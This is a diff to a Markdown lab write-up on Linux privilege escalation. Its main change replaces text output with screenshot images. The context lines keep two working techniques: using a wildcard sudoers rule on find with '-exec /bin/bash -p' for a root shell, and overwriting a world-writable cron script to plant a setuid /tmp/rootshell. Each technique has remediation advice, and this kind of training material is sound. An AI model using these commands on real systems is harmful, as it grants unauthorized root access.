@@ -133,12 +133,7 @@ sudo -l
 ```
 `sudo -l` - lists what you may run with `sudo`.
 
-Expected Output:
-```
-(ALL) NOPASSWD: /usr/bin/find /opt/lab/tools/*
-```
-The alarm bell is `*`: it matches any arguments at all - including `-exec /bin/bash -p \;`.
-
+<br><img width="852" height="152" alt="image" src="https://github.com/user-attachments/assets/c6c1926c-99f2-4045-b804-6dcae95afc77" />
 ## Exploitation
 ```
 sudo find /opt/lab/tools/ -exec /bin/bash -p \;
@@ -150,6 +145,7 @@ id
 
 ## Proof
 Inside the new shell, id prints uid=0(root).<br>
+<img width="570" height="102" alt="image" src="https://github.com/user-attachments/assets/1e5d9400-51b6-41ce-9ff7-5399f2a08ce1" />
 
 ## Remediation 
 No wildcards in sudoers command lists. Allow exact binaries with fixed arguments, or a reviewed wrapper script that runs the one thing users need. `sudo -l` is the first step in any enumeration.
@@ -166,6 +162,8 @@ find / -perm -0002 -type f 2>/dev/null | grep -v -E '^/(proc|sys|dev|run|tmp|var
 * `-perm -0002` matches files with the "other write" bit set (world-writable).
 * `grep -v -E '^/(proc|sys|dev|run|tmp|var/tmp)'` hides expected noisy paths (`-v` inverts the match, `-E` enables extended regex, `^` anchors to line start)
 
+<img width="867" height="191" alt="image" src="https://github.com/user-attachments/assets/8480f129-81f5-4d3e-8c52-41f57d6d8513" />
+
 ## Exploitation
 ```
 cat > /opt/lab/scripts/rotate.sh <<'EOF'
@@ -178,10 +176,9 @@ the cron line is */5 * * * *, so root runs your code at the next 5-minute bounda
 /tmp/rootshell -p 
 id
 ```
-
 ## Proof
 The output of the script you created, /tmp/rootshell -p, id, and your hostname:<br>
-[SCREENSHOT]
+<img width="873" height="301" alt="image" src="https://github.com/user-attachments/assets/d64f23c1-9ca6-410d-b93b-3200e7a20ed4" />
 
 ## Remediation
 Root-run scripts must be owned by root and mode `0755`. Audit cron-referenced files for their modes regularly; a world-writable file referenced from `/etc/cron.d/` is an incident, not a finding.
